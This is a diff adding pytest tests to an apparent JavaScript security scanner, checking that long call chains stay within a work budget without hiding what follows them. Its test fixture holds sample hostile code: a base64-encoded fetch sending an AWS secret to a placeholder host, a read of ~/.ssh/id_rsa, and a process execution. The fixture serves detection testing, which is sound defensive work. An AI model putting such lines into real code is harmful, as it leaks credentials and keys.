@@ -212,3 +212,42 @@ def test_local_imports_become_graph_edges():
     ]
     _, edges = analyze_static_ast(files)
     assert set(edges) == {("src/index.js", "src/util.js"), ("src/index.js", "src/lib/index.ts")}
+
+
+# --- Work budget -----------------------------------------------------------------------------------------------------
+# Each call resolves its callee and arguments down to MAX_DEPTH, so a chain of calls costs 40 times its length:
+# 5 to 6 s for one 150 KB file before the budget. Past it, nesting is followed two levels deep only.
+_AFTER_THE_CHAIN = (
+    "\nconst cp = require('child_process'); cp.exec('id');\n"
+    "eval(atob('" + base64.b64encode(b"fetch('https://x.invalid', {method: 'POST', body: process.env.AWS_SECRET})").decode() + "'));\n"
+    "require('fs').readFileSync(require('os').homedir() + '/.ssh/id_rsa');\n"
+)
+_CHAINS = {
+    "tagged-templates": "`" * 140000 + "\n",
+    "call-chain": "f" + "()" * 70000 + ";",
+    "nested-calls": "f(" * 30000 + ")" * 30000 + ";",
+    "fluent-chain": "require('fs')" + ".a()" * 30000 + ";",
+}
+
+
+@pytest.mark.parametrize("name", list(_CHAINS))
+def test_call_chains_exhaust_the_budget_without_hiding_what_follows(name):
+    src = _CHAINS[name] + _AFTER_THE_CHAIN
+    rf = RepoFile(path="lib/app.js", content=src, size=len(src), language="javascript", category="code")
+    start = time.monotonic()
+    findings, _ = analyze_js_ts(rf, set())
+    assert time.monotonic() - start < 8
+    titles = {f.title for f in findings}
+    assert ("medium", "JavaScript file too costly to analyze completely") in {(f.severity, f.title) for f in findings}
+    assert "Dynamic JavaScript code execution" in titles
+    assert "Sensitive credential file access in JS/TS" in titles
+    assert any(t.startswith("Process execution in a file handling secrets") for t in titles)
+    assert any(t.startswith("[Decoded Base64]") for t in titles)
+
+
+def test_ordinary_code_stays_well_under_the_budget():
+    # The costliest of 6 000 real npm files used 76 000 steps; the budget is 500 000.
+    src = "\n".join(f"const v{i} = items.map((x) => x.a{i}).filter(Boolean).join(',') + 'k{i}';" for i in range(1500))
+    rf = RepoFile(path="lib/app.js", content=src, size=len(src), language="javascript", category="code")
+    findings, _ = analyze_js_ts(rf, set())
+    assert not any(f.title.startswith("JavaScript file too costly") for f in findings)
